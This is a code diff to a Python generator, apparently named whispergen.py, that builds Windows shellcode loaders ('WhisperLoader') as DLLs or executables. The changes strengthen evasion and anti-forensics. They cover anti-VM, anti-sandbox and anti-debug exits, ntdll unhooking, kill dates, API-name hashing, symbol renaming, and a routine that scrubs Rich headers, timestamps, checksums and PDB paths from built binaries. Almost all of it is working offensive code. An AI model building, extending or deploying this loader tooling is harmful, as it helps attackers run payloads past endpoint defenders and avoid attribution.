@@ -634,6 +634,7 @@ def _toolsets(indent: str) -> str:
 
 def patch_vcproj(text: str, exe_name: str, is_dll: bool, debug: bool) -> str:
     """Apply the build choices to a copy of WhisperLoader.vcxproj (x64 configurations only)."""
+    text = text.replace("\r\n", "\n")                           # a CRLF working copy (git autocrlf) keeps the anchors valid
     m = re.search(r"<ItemDefinitionGroup Condition=\"'\$\(Configuration\)\|\$\(Platform\)'=='Release\|x64'\">.*?</ItemDefinitionGroup>", text, re.S)
     if not m:
         raise RuntimeError("vcxproj: Release|x64 ItemDefinitionGroup not found")
@@ -642,13 +643,14 @@ def patch_vcproj(text: str, exe_name: str, is_dll: bool, debug: bool) -> str:
         block = _replace_once(block, "<GenerateDebugInformation>true</GenerateDebugInformation>", "<GenerateDebugInformation>false</GenerateDebugInformation>")
     text = text.replace(m.group(0), block)
 
-    if is_dll:                                     # before the TargetName insertion, which edits the Release|x64 group
+    if is_dll:                                     # before the TargetName insertion, which edits the same two groups
         for cfg in ("Debug|x64", "Release|x64"):
             anchor = f"<PropertyGroup Condition=\"'$(Configuration)|$(Platform)'=='{cfg}'\" Label=\"Configuration\">\n    <ConfigurationType>Application</ConfigurationType>"
             text = _replace_once(text, anchor, anchor.replace("Application", "DynamicLibrary"))
 
-    anchor = "<PropertyGroup Condition=\"'$(Configuration)|$(Platform)'=='Release|x64'\" Label=\"Configuration\">"
-    text = _replace_once(text, anchor, f"{anchor}\n    <TargetName>{exe_name}</TargetName>")
+    for cfg in ("Debug|x64", "Release|x64"):                     # the output name of both x64 configurations
+        anchor = f"<PropertyGroup Condition=\"'$(Configuration)|$(Platform)'=='{cfg}'\" Label=\"Configuration\">"
+        text = _replace_once(text, anchor, f"{anchor}\n    <TargetName>{exe_name}</TargetName>")
 
     text = re.sub(r"([ \t]*)<PlatformToolset>[^<]*</PlatformToolset>", lambda m: _toolsets(m.group(1)), text)
     return text
@@ -672,36 +674,86 @@ def copy_project(out: Path) -> Path:
 
 
 def clean_pe(path: Path, rng: random.Random) -> dict:
-    """Scrub build fingerprints from a built PE: Rich header, timestamps and the Debug directory."""
+    """Scrub build fingerprints from a built PE: the Rich header, the timestamps (COFF, export, resource), the
+    checksum and the Debug directory with the data it points at (the PDB path). Section headers are not touched:
+    they carry no timestamp, and their virtual sizes are what the Windows loader maps."""
     data = bytearray(path.read_bytes())
-    e_lfanew = struct.unpack_from("<I", data, 0x3C)[0]
-    rich = False
-    if e_lfanew > 0x80:
-        rich = b"Rich" in data[0x80:e_lfanew]
-        data[0x80:e_lfanew] = b"\x00" * (e_lfanew - 0x80)
+    size = len(data)
+    name = path.name
+
+    def need(end: int, what: str) -> None:
+        if end > size:
+            raise ScrubError(f"{name}: not a PE file, or truncated: {what} is cut off at the end of the file")
+
+    def u16(off: int) -> int:
+        need(off + 2, "a header field")
+        return struct.unpack_from("<H", data, off)[0]
+
+    def u32(off: int) -> int:
+        need(off + 4, "a header field")
+        return struct.unpack_from("<I", data, off)[0]
+
+    need(0x40, "the DOS header")
+    e_lfanew = u32(0x3C)
+    if e_lfanew + 24 > size:
+        raise ScrubError(f"{name}: not a PE file (e_lfanew 0x{e_lfanew:X} lies outside the file)")
     if data[e_lfanew:e_lfanew + 4] != b"PE\x00\x00":
-        raise ScrubError(f"{path}: not a PE file")
+        raise ScrubError(f"{name}: not a PE file (no PE signature)")
+    # Rich header: XOR-masked with a key, 'DanS'^key at its start and 'Rich' + key at its end, behind the DOS stub
+    rich = data.find(b"Rich", 0x40, e_lfanew - 4)
+    start = 0x80                                               # the DOS stub is 0x40 bytes long; the header, if any, starts after it
+    if rich != -1:
+        dans = bytes(b ^ k for b, k in zip(b"DanS", data[rich + 4:rich + 8]))
+        at = data.find(dans, 0x40, rich)
+        if at != -1:
+            start = at
+    if start < e_lfanew:
+        data[start:e_lfanew] = b"\x00" * (e_lfanew - start)
+    nsections = u16(e_lfanew + 6)
+    opt_size = u16(e_lfanew + 20)
+    opt = e_lfanew + 24
+    magic = u16(opt)
+    if magic not in (0x10B, 0x20B):
+        raise ScrubError(f"{name}: not a PE file (optional-header magic 0x{magic:X})")
+    dd = opt + (112 if magic == 0x20B else 96)                 # the data directories: PE32+ after 112 bytes, PE32 after 96
+    ndirs = u32(dd - 4)
+    if ndirs > 16 or opt_size < dd - opt + 8 * ndirs:
+        raise ScrubError(f"{name}: not a PE file (SizeOfOptionalHeader {opt_size}, NumberOfRvaAndSizes {ndirs})")
+    sec = opt + opt_size
+    need(sec + 40 * nsections, "the section table")
     now = int(datetime.now(timezone.utc).timestamp())
     stamp = rng.randrange(now - 365 * 86400, now)
-    struct.pack_into("<I", data, e_lfanew + 8, stamp)
-    nsections = struct.unpack_from("<H", data, e_lfanew + 6)[0]
-    opt_size = struct.unpack_from("<H", data, e_lfanew + 20)[0]
-    for i in range(nsections):
-        struct.pack_into("<I", data, e_lfanew + 24 + opt_size + 40 * i + 8, 0)
-    opt_magic = struct.unpack_from("<H", data, e_lfanew + 24)[0]
-    dd = e_lfanew + 24 + (112 if opt_magic == 0x20B else 96) + 6 * 8
-    struct.pack_into("<II", data, dd, 0, 0)
-    # Export directory timestamp (DLLs): data directory 0 RVA -> file offset through the section table
-    exp_rva = struct.unpack_from("<I", data, dd - 6 * 8)[0]
-    if exp_rva:
-        sec = e_lfanew + 24 + opt_size
+    struct.pack_into("<I", data, e_lfanew + 8, stamp)           # IMAGE_FILE_HEADER.TimeDateStamp
+    struct.pack_into("<I", data, opt + 64, 0)                   # IMAGE_OPTIONAL_HEADER.CheckSum: stale after every edit
+
+    def file_off(rva: int, length: int, what: str) -> int:
+        """File offset of rva..rva+length, which has to lie inside one section."""
         for i in range(nsections):
-            va, raw_size, raw_ptr = struct.unpack_from("<III", data, sec + 40 * i + 12)
-            if va <= exp_rva < va + max(raw_size, 1):
-                struct.pack_into("<I", data, exp_rva - va + raw_ptr + 4, stamp)      # IMAGE_EXPORT_DIRECTORY.TimeDateStamp
-                break
+            vsize, va, raw_size, raw_ptr = struct.unpack_from("<IIII", data, sec + 40 * i + 8)
+            if va <= rva and rva + length <= va + max(vsize, raw_size):
+                off = raw_ptr + rva - va
+                need(off + length, what)
+                return off
+        raise ScrubError(f"{name}: {what} (RVA 0x{rva:X}) is outside every section")
+
+    if ndirs > 0 and u32(dd):                                   # IMAGE_EXPORT_DIRECTORY.TimeDateStamp
+        struct.pack_into("<I", data, file_off(u32(dd), 40, "the export directory") + 4, stamp)
+    if ndirs > 2 and u32(dd + 16):                              # IMAGE_RESOURCE_DIRECTORY.TimeDateStamp
+        struct.pack_into("<I", data, file_off(u32(dd + 16), 16, "the resource directory") + 4, 0)
+    debug = 0
+    if ndirs > 6:
+        dbg_rva, dbg_size = struct.unpack_from("<II", data, dd + 48)
+        if dbg_rva and dbg_size:
+            dbg = file_off(dbg_rva, dbg_size, "the Debug directory")
+            for i in range(dbg_size // 28):                     # IMAGE_DEBUG_DIRECTORY entries
+                data_size, _, raw_ptr = struct.unpack_from("<III", data, dbg + 28 * i + 16)
+                if data_size and raw_ptr and raw_ptr + data_size <= size:      # the CodeView record with the PDB path
+                    data[raw_ptr:raw_ptr + data_size] = b"\x00" * data_size
+            debug = dbg_size // 28
+            data[dbg:dbg + dbg_size] = b"\x00" * dbg_size
+            struct.pack_into("<II", data, dd + 48, 0, 0)
     path.write_bytes(data)
-    return dict(rich=rich, timestamp=stamp, sections=nsections)
+    return dict(rich=rich != -1, timestamp=stamp, sections=nsections, debug=debug, resource=bool(ndirs > 2 and u32(dd + 16)))
 
 
 def render_makefile(d: dict) -> str:
@@ -780,7 +832,7 @@ def render_readme(args, d: dict, argv: list, rename: dict) -> str:
     ]
     L = ["# Generated WhisperLoader project", "",
          "Written by `tools/whispergen.py`: every value below is baked into `WhisperLoader/Generated.h` / `Generated.c`.",
-         "The same command with the same `--seed` reproduces byte-identical files.", "",
+         "The same command with the same `--seed` reproduces byte-identical files (into an empty directory: remove the old `-o DIR` first).", "",
          "```", "python3 tools/whispergen.py " + " ".join(shlex.quote(a) for a in argv), "```", ""]
     L += ["| setting | value |", "|---|---|"]
     L += [f"| {k} | {v} |" for k, v in rows]
@@ -816,11 +868,36 @@ def parse_date_ft(text: str, flag: str, end_of_day: bool) -> int:
         raise Usage(f"{flag}: expected YYYY-MM-DD, got '{text}'")
     if end_of_day:
         day += timedelta(hours=23, minutes=59, seconds=59)
-    return int((day - FILETIME_EPOCH).total_seconds()) * 10_000_000
+    ft = int((day - FILETIME_EPOCH).total_seconds()) * 10_000_000
+    if ft < 0:
+        raise Usage(f"{flag}: {text} is before 1601-01-01, the start of the FILETIME epoch")
+    return ft
+
+
+def parse_int(text: str) -> int:
+    """argparse type of --seed: decimal or 0x / 0o / 0b prefixed."""
+    return int(text, 0)
 
 
 def split_list(text) -> list:
     return [n.strip() for n in text.split(",") if n.strip()] if text else []
+
+
+# (flag, destination) of every option that takes a string: an empty one is a mistake, never "the default"
+STRING_OPTIONS = (("--shellcode", "shellcode"), ("--exports", "exports"), ("--preset", "preset"), ("--cc", "cc"), ("--out", "out"),
+                  ("--pe", "pe"), ("--target", "target"), ("--exclude", "exclude"), ("--parent", "parent"), ("--sleep", "sleep"),
+                  ("--killdate", "killdate"), ("--notbefore", "notbefore"), ("--os-build", "os_build"), ("--chunk-delay", "chunk_delay"),
+                  ("--flip-delay", "flip_delay"), ("--key", "key"), ("--hash-seed", "hash_seed"), ("--hash-algo", "hash_algo"),
+                  ("--exe-name", "exe_name"))
+# An --exports name becomes a C identifier next to windows.h: a keyword of C or a macro of that header cannot be one
+RESERVED_EXPORT_NAMES = frozenset("""
+    auto break case char const continue default do double else enum extern for goto if inline int long register
+    restrict return short signed sizeof static struct switch typedef union unsigned void volatile while alignas
+    alignof bool true false nullptr NULL TRUE FALSE far near small interface min max IN OUT OPTIONAL VOID CONST BYTE
+    WORD DWORD CHAR WCHAR BOOL FLOAT INT UINT LONG ULONG BOOLEAN SHORT USHORT HANDLE ERROR DELETE IGNORE YIELD
+    CreateFile DeleteFile CopyFile MoveFile LoadLibrary GetProcAddress GetMessage SendMessage MessageBox ReadFile
+    WriteFile CloseHandle GetCurrentTime GetTickCount Sleep
+""".split())
 
 
 def build_parser() -> argparse.ArgumentParser:
@@ -836,7 +913,8 @@ def build_parser() -> argparse.ArgumentParser:
     fmt.add_argument("--dll", action="store_true", help="emit a DLL (default): the --exports functions, each runs the pipeline once")
     fmt.add_argument("--exe", action="store_true", help="emit a console executable (wmain) instead of the DLL")
     o.add_argument("--exports", "--export", metavar="LIST",
-                   help="comma-separated DLL export names, each `void NAME(void)` runs the pipeline once (default: Execute)")
+                   help="comma-separated DLL export names, each a C identifier that is neither a C keyword nor a windows.h macro; "
+                        "each `void NAME(void)` runs the pipeline once (default: Execute)")
     o.add_argument("--no-encrypt", action="store_true", help="embed the shellcode as raw bytes instead of AES-256-CBC")
     o.add_argument("--selftest", action="store_true", help="AES NIST vectors + hash cross-checks, exit 1 on FAIL (also runs before every generation)")
     o.add_argument("--preset", choices=("baseline", "hardened"),
@@ -844,7 +922,7 @@ def build_parser() -> argparse.ArgumentParser:
     o.add_argument("--cc", metavar="CC", default="x86_64-w64-mingw32-gcc",
                    help="mingw-w64 compiler --build uses on Linux (default x86_64-w64-mingw32-gcc)")
     o.add_argument("-o", "--out", metavar="DIR", help="output project directory, created unless it is empty (default: dist/<exe-name>)")
-    o.add_argument("--in-place", action="store_true", help="write into this repo instead of a project copy: WhisperLoader/Generated.h + Generated.c, the Makefile and README.generated.md (ignores -o)")
+    o.add_argument("--in-place", action="store_true", help="write into this repo instead of a project copy: WhisperLoader/Generated.h + Generated.c, the Makefile and README.generated.md (ignores -o; the repository's own .vcxproj is left as it is)")
     o.add_argument("--build", action="store_true",
                    help="build after generating: msbuild on Windows, otherwise the generated Makefile with the mingw-w64 cross compiler")
     o.add_argument("--pe", metavar="FILE", help="only scrub an already-built PE (no generation)")
@@ -860,8 +938,8 @@ def build_parser() -> argparse.ArgumentParser:
     b.add_argument("--timeout", metavar="MS", type=int, default=5000, help="TNC_WAIT_TIMEOUT_MS: ceiling per TNC chunk (default 5000)")
     b.add_argument("--no-harden", action="store_true", help="spawn the Writer/Flipper children without the hardened mitigation policy")
     b.add_argument("--sleep", metavar="SEC[-SEC]", default="0", help="jittered NtDelayExecution before anything else; accelerated clocks fail the run")
-    b.add_argument("--killdate", metavar="DATE", help="YYYY-MM-DD: exit silently afterwards")
-    b.add_argument("--notbefore", metavar="DATE", help="YYYY-MM-DD: exit silently before")
+    b.add_argument("--killdate", metavar="DATE", help="YYYY-MM-DD (UTC): exit silently afterwards")
+    b.add_argument("--notbefore", metavar="DATE", help="YYYY-MM-DD (UTC): exit silently before")
     b.add_argument("--os-build", metavar="MIN[-MAX]", help="run only on these PEB.OSBuildNumber values (one value = exact)")
     b.add_argument("--chunk-delay", metavar="MS[-MS]", default="0", help="random pause between TNC chunks")
     b.add_argument("--flip-delay", metavar="MS[-MS]", default="0", help="Flipper pause before the RW -> RX flip")
@@ -875,22 +953,27 @@ def build_parser() -> argparse.ArgumentParser:
     h.add_argument("--anti-vm", "--no-vm", dest="anti_vm", action="store_true",
                    help="exit on the CPUID hypervisor bit / vendor string or a VM vendor string in the SMBIOS tables")
     h.add_argument("--anti-parent", action="store_true", help="exit unless the parent process image is one of the --parent names")
-    h.add_argument("--parent", metavar="LIST", help="expected launcher image names for --anti-parent (default explorer.exe)")
+    h.add_argument("--parent", metavar="LIST", help="expected launcher image names for --anti-parent (default explorer.exe; each at most 63 characters)")
     h.add_argument("--anti-sandbox", "--sandbox-checks", dest="anti_sandbox", action="store_true",
-                   help="anti-debug gates + process / RAM / uptime floors: exit silently when any fails")
+                   help="anti-debug gates, process / RAM / uptime floors and known sandbox user and computer names: exit silently when any fails")
     h.add_argument("--unhook-ntdll", action="store_true",
                    help="map a fresh copy of ntdll.dll from disk and restore its .text before any API resolution")
     h.add_argument("--min-uptime", metavar="MIN", type=int, help="minimum boot uptime in minutes (default 10, needs --anti-sandbox)")
     h.add_argument("--min-cpus", metavar="N", type=int, help="minimum processor count (default 2, needs --anti-sandbox)")
-    h.add_argument("--min-ram-gb", metavar="N", type=int, help="minimum physical RAM in GB (default 4, needs --anti-sandbox)")
-    h.add_argument("--min-disk-gb", metavar="N", type=int, help="minimum C: free/total size in GB (default 60, needs --anti-sandbox)")
+    h.add_argument("--min-ram-gb", metavar="N", type=int,
+                   help="minimum physical RAM in GiB, counted strictly - a machine sold as 4 GB reports a little under 4 (default 4, needs --anti-sandbox)")
+    h.add_argument("--min-disk-gb", metavar="N", type=int,
+                   help="minimum total size of the system drive in GiB, counted strictly - a 64 GB disk holds 59.6 GiB (default 60, needs --anti-sandbox)")
     h.add_argument("--min-procs", metavar="N", type=int, help="minimum process count (default 25, needs --anti-sandbox)")
 
     s = p.add_argument_group("static")
     s.add_argument("--debug", action="store_true", help="WL_DEBUG=1 and keep debug info in the Release vcxproj")
-    s.add_argument("--rename", action="store_true",
-                   help="seeded per-build renaming of the template's functions, globals, macros and assembly labels (not with --in-place)")
-    s.add_argument("--seed", metavar="INT", type=lambda t: int(t, 0), help="deterministic generation: key material, renames, algorithm choice, every random choice")
+    s.add_argument("--rename", action=argparse.BooleanOptionalAction,
+                   help="seeded per-build renaming of the template's functions, globals, macros and assembly labels (not with --in-place; "
+                        "--no-rename turns a preset's renaming off)")
+    s.add_argument("--seed", metavar="INT", type=parse_int,
+                   help="deterministic generation: key material, renames, algorithm choice, every random choice "
+                        "(the build key is derived from it: a seeded build's key is no secret unless --key is given as well)")
     s.add_argument("--key", metavar="HEX64", help="32-byte build key (default: from --seed, else random; or the root of the context key)")
     s.add_argument("--hash-seed", metavar="HEX8", help="WL_HASH_SEED XORed into every API/module/name hash (default: random, 0 disables)")
     s.add_argument("--hash-algo", "--hash", dest="hash_algo", choices=HASH_ALGS + ("random",), default="crc32",
@@ -905,6 +988,9 @@ def validate(args, parser) -> None:
     def fail(msg):
         raise Usage(msg)
 
+    for flag, dest in STRING_OPTIONS:
+        if getattr(args, dest) == "":
+            fail(f"--{flag}: must not be empty")
     if args.pe:
         if not Path(args.pe).is_file():
             fail(f"--pe: '{args.pe}' is not a file")
@@ -912,10 +998,13 @@ def validate(args, parser) -> None:
     if args.selftest:
         return
     if args.shellcode:
-        binp = Path(args.shellcode)
-        if not binp.is_file():
+        if not Path(args.shellcode).is_file():
             fail(f"--shellcode: '{args.shellcode}' is not a file")
-        if binp.stat().st_size == 0:
+        try:
+            args.payload = Path(args.shellcode).read_bytes()
+        except OSError as e:
+            fail(f"--shellcode: cannot read '{args.shellcode}': {e.strerror or e}")
+        if not args.payload:
             fail("--shellcode: file is empty")
     if args.key is not None and not re.fullmatch(r"[0-9a-fA-F]{64}", args.key):
         fail("--key: expected 64 hex characters")
@@ -924,12 +1013,13 @@ def validate(args, parser) -> None:
     args.hash_seed = int(args.hash_seed, 16) if args.hash_seed is not None else None
     if not 100 <= args.timeout <= 3_600_000:
         fail("--timeout: 100..3600000 ms")
-    if args.sleep_base < 0:
-        fail("--sleep-base must not be negative")
-    if not re.fullmatch(r"[A-Za-z0-9_.-]{1,60}", args.exe_name):
-        fail(f"--exe-name: '{args.exe_name}' must match [A-Za-z0-9_.-]{{1,60}}")
-    if not re.sub(r"\.(exe|dll)$", "", args.exe_name, flags=re.I):
-        fail("--exe-name: must not be empty once .exe/.dll is stripped")
+    if not 0 <= args.sleep_base <= 2_000_000_000:                    # its 1.5x jitter must still fit a UINT32
+        fail("--sleep-base: 0..2000000000 ms")
+    if not re.fullmatch(r"[A-Za-z0-9_.-]{1,60}", args.exe_name) or args.exe_name.startswith(("-", ".")):
+        fail(f"--exe-name: '{args.exe_name}' must match [A-Za-z0-9_.-]{{1,60}} and not start with '.' or '-'")
+    args.exe_base = re.sub(r"\.(exe|dll)$", "", args.exe_name, flags=re.I)
+    if not args.exe_base or re.fullmatch(r"(?i)con|prn|aux|nul|com[1-9]|lpt[1-9]|conin\$|conout\$", args.exe_base):
+        fail(f"--exe-name: '{args.exe_name}' must be a name Windows can create a file under")
     args.exports = split_list(args.exports) if args.exports else []
     if args.exports and args.exe:
         fail("--exports only applies to the DLL form (drop --exe)")
@@ -940,6 +1030,8 @@ def validate(args, parser) -> None:
             fail(f"--exports: '{e}' must be a C identifier (letters, digits, underscore; max 64 chars)")
         if e in template_symbols() or e.startswith(("WL_", "WLH_")):
             fail(f"--exports: '{e}' collides with a template symbol")
+        if e in RESERVED_EXPORT_NAMES:
+            fail(f"--exports: '{e}' is a C keyword or a windows.h macro, not a usable identifier")
     if len(set(args.exports)) != len(args.exports):
         fail("--exports: duplicate name")
     if len(args.exports) > 16:
@@ -950,8 +1042,8 @@ def validate(args, parser) -> None:
     if args.parent and not args.anti_parent:
         fail("--parent requires --anti-parent")
     for n in args.parents:
-        if not re.fullmatch(r"[\x20-\x7e]{1,255}", n):
-            fail(f"--parent: '{n}' must be 1-255 printable ASCII characters")
+        if not re.fullmatch(r"[\x20-\x7e]{1,63}", n):
+            fail(f"--parent: '{n}' must be 1-63 printable ASCII characters (the loader keeps 63 characters of an image name)")
     for flag, names in (("--target", split_list(args.target)), ("--exclude", split_list(args.exclude))):
         for n in names:
             if not re.fullmatch(r"[\x20-\x7e]{1,255}", n):
@@ -963,15 +1055,22 @@ def validate(args, parser) -> None:
     args.sleep = parse_range(args.sleep, "--sleep")
     args.chunk_delay = parse_range(args.chunk_delay, "--chunk-delay")
     args.flip_delay = parse_range(args.flip_delay, "--flip-delay")
+    if args.sleep[1] > 0xFFFFFFFF // 1000:                           # seconds, turned into a UINT32 of milliseconds
+        fail(f"--sleep: at most {0xFFFFFFFF // 1000} seconds")
+    for flag, r in (("--chunk-delay", args.chunk_delay), ("--flip-delay", args.flip_delay)):
+        if r[1] > 0xFFFFFFFF:
+            fail(f"{flag}: at most {0xFFFFFFFF} ms")
     if args.os_build:
         args.os_build = parse_range(args.os_build, "--os-build")
         if args.os_build[1] == 0:
             fail("--os-build: MAX must not be 0")
+        if args.os_build[1] > 0xFFFF:                                 # PEB.OSBuildNumber is a USHORT
+            fail("--os-build: at most 65535")
     else:
         args.os_build = (0, 0)
     args.notbefore = parse_date_ft(args.notbefore, "--notbefore", False) if args.notbefore else 0
     args.killdate = parse_date_ft(args.killdate, "--killdate", True) if args.killdate else 0
-    if args.killdate < args.notbefore:
+    if args.killdate and args.notbefore and args.killdate < args.notbefore:
         fail("--killdate must not be before --notbefore")
 
     thresholds = {k: getattr(args, k) for k in ("min_uptime", "min_cpus", "min_ram_gb", "min_disk_gb", "min_procs")}
@@ -979,16 +1078,21 @@ def validate(args, parser) -> None:
     for k, v in given.items():
         if v < 0:
             fail(f"--{k.replace('_', '-')}: must not be negative")
+        if v > 0x7FFFFFFF:
+            fail(f"--{k.replace('_', '-')}: must be at most 2147483647")
     if given and not args.anti_sandbox:
         fail(f"--{next(iter(given)).replace('_', '-')} requires --anti-sandbox")
     for k, v in dict(min_uptime=10, min_cpus=2, min_ram_gb=4, min_disk_gb=60, min_procs=25).items():
         if getattr(args, k) is None:
             setattr(args, k, v)
 
-    args.exe_base = re.sub(r"\.(exe|dll)$", "", args.exe_name, flags=re.I)
+    out_given = args.out is not None
     args.out = Path(args.out) if args.out else Path("dist") / args.exe_base
-    if not args.in_place and args.out.exists() and any(args.out.iterdir()):
-        fail(f"-o: '{args.out}' exists and is not empty")
+    if not args.in_place:
+        if args.out.exists() and not args.out.is_dir():
+            fail(f"-o: '{args.out}' exists and is not a directory")
+        if args.out.is_dir() and any(args.out.iterdir()):
+            fail(f"{'-o' if out_given else 'the default output directory'}: '{args.out}' exists and is not empty (remove it, or pass -o DIR)")
 
 
 def generate(args, argv=()) -> dict:
@@ -1001,7 +1105,7 @@ def generate(args, argv=()) -> dict:
     context_keyed = 1 if targets and not args.no_context_key and encrypt else 0
     alg = rng.choice(HASH_ALGS) if args.hash_algo == "random" else args.hash_algo
 
-    plain = Path(args.shellcode).read_bytes() if args.shellcode else PLACEHOLDER
+    plain = args.payload if args.shellcode else PLACEHOLDER          # read by validate()
     enc_len = (len(plain) + 15) & ~15 if encrypt else len(plain)
     # Random padding + fresh mask/IVs/roles: the same .bin never produces the same binary twice
     padded = plain + rng.randbytes(enc_len - len(plain)) if encrypt else plain
@@ -1016,7 +1120,7 @@ def generate(args, argv=()) -> dict:
     api_hashes = [(n, api_hash(n, hash_seed, alg)) for n in API_NAMES]
     module_hashes = [(n, name_hash(n, hash_seed, alg)) for n in MODULE_NAMES]
     while any(h >> 16 == 0 for _, h in api_hashes + module_hashes):
-        hash_seed ^= 0x00010001
+        hash_seed = (hash_seed + 1) & 0xFFFFFFFF           # counted up, not XORed: an XOR with a constant has period 2
         api_hashes = [(n, api_hash(n, hash_seed, alg)) for n in API_NAMES]
         module_hashes = [(n, name_hash(n, hash_seed, alg)) for n in MODULE_NAMES]
     if args.hash_seed is not None and hash_seed != args.hash_seed:
@@ -1138,10 +1242,18 @@ def run_build(args, d: dict, out: Path, rng: random.Random) -> None:
                   file=sys.stderr)
             print(f"    make -C {out} CC={args.cc}", file=sys.stderr)
             sys.exit(3)
+        if not shutil.which("make"):
+            print("[!] make not found: install GNU make (Fedora: sudo dnf install make, Debian/Ubuntu: sudo apt install make), "
+                  "or open WhisperLoader.sln in Visual Studio", file=sys.stderr)
+            sys.exit(3)
         cmd = ["make", "-C", str(out), f"CC={args.cc}"]
         pe = out / d["file_name"]
 
-    r = subprocess.run(cmd, capture_output=True, text=True)
+    try:
+        r = subprocess.run(cmd, capture_output=True, text=True)
+    except OSError as e:
+        print(f"[!] cannot run {cmd[0]}: {e.strerror}", file=sys.stderr)
+        sys.exit(3)
     if r.returncode:
         print(f"[!] {cmd[0]} failed (exit {r.returncode}); last log lines:", file=sys.stderr)
         for line in (r.stdout + r.stderr).splitlines()[-40:]:
@@ -1155,7 +1267,7 @@ def run_build(args, d: dict, out: Path, rng: random.Random) -> None:
             print(f"[!] PE scrub failed: {e}", file=sys.stderr)
             sys.exit(4)
         print(f"[+] PE scrubbed: Rich header {'present, removed' if info['rich'] else 'absent'}, timestamp 0x{info['timestamp']:08X}, "
-              f"{info['sections']} section stamps and the Debug directory zeroed")
+              f"{info['debug']} debug entr{'y' if info['debug'] == 1 else 'ies'}, the checksum cleared{', the resource timestamp cleared' if info['resource'] else ''}")
     print(f"[+] {pe}  sha256 {sha256_file(pe)}")
 
 
@@ -1202,18 +1314,26 @@ def main(argv=None) -> int:
             print(f"[!] PE scrub failed: {e}", file=sys.stderr)
             return 4
         print(f"[+] {args.pe}: Rich header {'present, removed' if info['rich'] else 'absent'}, timestamp 0x{info['timestamp']:08X}, "
-              f"{info['sections']} section stamps and the Debug directory zeroed")
+              f"{info['debug']} debug entr{'y' if info['debug'] == 1 else 'ies'}, the checksum cleared{', the resource timestamp cleared' if info['resource'] else ''}")
         return 0
     ok, report = selftest()                                 # never generate from a failing cipher / hash
     if not ok:
         print("\n".join(report), file=sys.stderr)
         print("[!] selftest FAIL - nothing generated", file=sys.stderr)
         return 1
+    fresh = not args.in_place and not args.out.exists()     # a directory this run created is taken away again when writing fails
     d = generate(args, argv)
     try:
         proj = write_outputs(args, d)
     except Usage as e:                                   # e.g. an --exports name that collides with a template symbol
+        if fresh:
+            shutil.rmtree(args.out, ignore_errors=True)
         parser.error(str(e))
+    except OSError as e:
+        if fresh:
+            shutil.rmtree(args.out, ignore_errors=True)
+        print(f"[!] cannot write the project: {e}", file=sys.stderr)
+        return 5
     print_summary(args, d, proj)
     if args.build:
         run_build(args, d, REPO if args.in_place else args.out, rng)
